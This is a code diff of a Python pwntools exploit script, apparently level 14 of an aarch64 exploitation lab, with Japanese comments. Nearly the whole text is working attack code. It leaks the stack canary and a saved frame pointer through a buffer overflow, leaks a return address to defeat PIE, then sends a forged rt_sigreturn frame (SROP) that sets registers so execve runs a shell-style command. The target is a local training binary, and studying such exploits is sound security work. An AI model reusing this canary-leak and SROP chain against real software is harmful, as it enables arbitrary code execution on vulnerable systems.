@@ -1,8 +1,14 @@
 """SROP。rt_sigreturn で全レジスタを復元して execve（Lv14）。"""
 
-from .common import *  # noqa: F401,F403
+from .common import *
 
 from . import marker as stage_marker
+
+MAX_ATTEMPTS = 20
+__NR_EXECVE = 221
+FPSIMD_MAGIC = 0x46508001
+FPSIMD_SIZE = 528
+
 
 def sigframe_aarch64(pc: int, sp: int, regs: dict) -> bytes:
     """aarch64 の rt_sigframe を組む（カーネルが実際に積むフレームをダンプして確定した配置）。
@@ -24,58 +30,80 @@ def sigframe_aarch64(pc: int, sp: int, regs: dict) -> bytes:
     f[560:568] = p64(sp)
     f[568:576] = p64(pc)
     f[576:584] = p64(0)                     # pstate
-    f[592:596] = p32(0x46508001)            # fpsimd_context.magic
-    f[596:600] = p32(528)                   # fpsimd_context.size
+    f[592:596] = p32(FPSIMD_MAGIC)          # fpsimd_context.magic
+    f[596:600] = p32(FPSIMD_SIZE)           # fpsimd_context.size
     return bytes(f)
 
-def run_level14() -> bool:
+def _stack_ranges(pid: int) -> list[tuple[int, int]]:
+    """スタック候補のアドレス範囲。ネイティブでは `[stack]`、qemu では無名 `rw-p` 領域も含む。"""
+    from aarch64qemu import HOST_IS_AARCH64
+
+    ranges = []
+    with open(f"/proc/{pid}/maps") as fp:
+        for line in fp:
+            parts = line.split()
+            lo_s, hi_s = parts[0].split("-")
+            if "[stack]" in line:
+                if HOST_IS_AARCH64:
+                    return [(int(lo_s, 16), int(hi_s, 16))]
+            elif not HOST_IS_AARCH64 and len(parts) == 5 and parts[1].startswith("rw"):
+                lo, hi = int(lo_s, 16), int(hi_s, 16)
+                if hi - lo >= 0x100000:
+                    ranges.append((lo, hi))
+    return ranges
+
+
+def main() -> bool:
     """SROP。x8 = 139 で rt_sigreturn を呼び、フレームから x0/x1/x2/x8/pc を復元して execve。"""
-    elf = ELF("./hello_aarch64_big", checksec=False)
+    elf = ELF(binary("hello_aarch64_big"), checksec=False)
     sigret = elf.symbols["gadget_sigreturn"]
 
-    for attempt in range(1, 21):
-        io = process("./hello_aarch64_big", stdout=PIPE)
-        stack = [l for l in open(f"/proc/{io.pid}/maps") if "[stack]" in l][0].split()[0]
-        lo, hi = (int(x, 16) for x in stack.split("-"))
+    for attempt in range(1, MAX_ATTEMPTS + 1):
+        io = process(binary("hello_aarch64_big"), stdout=PIPE)
+        try:
+            stack_ranges = _stack_ranges(io.pid)
 
-        io.send(b"A" * 256 + b"\x41")
-        leak = recv_leak(io)[257:]
-        if len(leak) < 13:
-            io.close()
-            continue
-        canary = b"\x00" + leak[:7]
-        x29 = int.from_bytes(leak[7:13], "little")       # buf+280（有効なスタック）
-        if not (lo <= x29 < hi):
-            io.close()
-            continue
+            # 1 段目: buf[256] + canary[0]=0x41 を送って canary[1..7] と保存 x29 を漏らす
+            io.send(b"A" * 256 + b"\x41")
+            leak = recv_leak(io)[257:]
+            # 39/40bit VA（5B）と 48bit VA（6B）の両方を受ける
+            if len(leak) < 12:
+                continue
+            canary = b"\x00" + leak[:7]
+            x29 = int.from_bytes(leak[7:13], "little")       # buf+280（有効なスタック）
+            if not any(lo <= x29 < hi for lo, hi in stack_ranges):
+                continue
 
-        io.send(b"A" * 256 + b"\x41" + canary[1:] + b"B" * 8)
-        l2 = recv_leak(io)[272:]
-        if len(l2) < 6:
-            io.close()
-            continue
-        pie = pie_from_ret(elf, int.from_bytes(l2[:6], "little"))
-        if pie & 0xFFF or pie == 0:
-            io.close()
-            continue
+            # 2 段目: canary と保存 x29 を埋めて戻り先（main 内）を漏らし PIE ベースを逆算
+            io.send(b"A" * 256 + b"\x41" + canary[1:] + b"B" * 8)
+            l2 = recv_leak(io)[272:]
+            if len(l2) < 5:
+                continue
+            pie = pie_from_ret(elf, int.from_bytes(l2[:6], "little"))
+            if pie & 0xFFF or pie == 0:
+                continue
 
-        frame = sigframe_aarch64(
-            pc=pie + elf.symbols["gadget_syscall"],
-            sp=x29,
-            regs={0: pie + elf.symbols["binsh"],
-                  1: pie + elf.symbols["argv_lv14"],
-                  2: 0,
-                  8: 221},
-        )
-        payload = b"A" * 256 + canary + b"B" * 8 + p64(pie + sigret) + frame
-        log.success(f"pie={pie:#x} sp={x29:#x} frame={len(frame)} バイト (attempt {attempt})")
-        io.send(payload)
-        io.shutdown("send")
-        out = io.recvall(timeout=5).decode(errors="replace")
-        print(out[-150:])
-        return stage_marker(14) in out
+            # 3 段目: rt_sigreturn 後の sigframe で execve(binsh, argv_lv14, NULL) を復元
+            frame = sigframe_aarch64(
+                pc=pie + elf.symbols["gadget_syscall"],
+                sp=x29,
+                regs={0: pie + elf.symbols["binsh"],
+                      1: pie + elf.symbols["argv_lv14"],
+                      2: 0,
+                      8: __NR_EXECVE},
+            )
+            payload = b"A" * 256 + canary + b"B" * 8 + p64(pie + sigret) + frame
+            log.success(f"pie={pie:#x} sp={x29:#x} frame={len(frame)} バイト (attempt {attempt})")
+            io.send(payload)
+            io.shutdown("send")
+            out = io.recvall(timeout=5).decode(errors="replace")
+            print(out[-OUT_TAIL:])
+            return stage_marker(14) in out
+        finally:
+            io.close()
+    log.failure(f"{MAX_ATTEMPTS} 回試しても SROP リーク／検証を完走できなかった")
     return False
 
 
 def run() -> bool:
-    return run_level14()
+    return main()
